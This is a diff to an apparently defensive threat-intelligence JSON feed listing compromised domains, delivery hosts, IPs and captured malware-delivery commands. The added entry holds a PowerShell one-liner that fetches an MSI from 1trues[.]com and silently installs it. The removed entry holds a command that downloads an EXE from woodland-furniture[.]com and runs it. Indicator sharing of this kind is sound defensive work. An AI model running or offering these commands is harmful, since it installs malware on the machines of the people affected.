@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "drillbitsusa.com",
+    "DeliveryUrl": [
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "129.121.81.107"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxpfjg1h007j0omlfjlahvwi",
+    "ScannedAt": "2026-12-16T01:06:22.895000+00:00"
+  },
+  {
     "UrlDomain": "neallynninc.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -4733,29 +4752,5 @@
     ],
     "ReportId": "cmxjquktp06zk0omlpko9kwns",
     "ScannedAt": "2026-12-12T01:36:21.062000+00:00"
-  },
-  {
-    "UrlDomain": "bankruptcyattorney4u.com",
-    "DeliveryUrl": [
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "162.244.93.14"
-    ],
-    "Related": [
-      {
-        "Value": "iture.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmxjq2lz506vk0omlgyng8jch",
-    "ScannedAt": "2026-12-12T01:14:36.172000+00:00"
   }
 ]
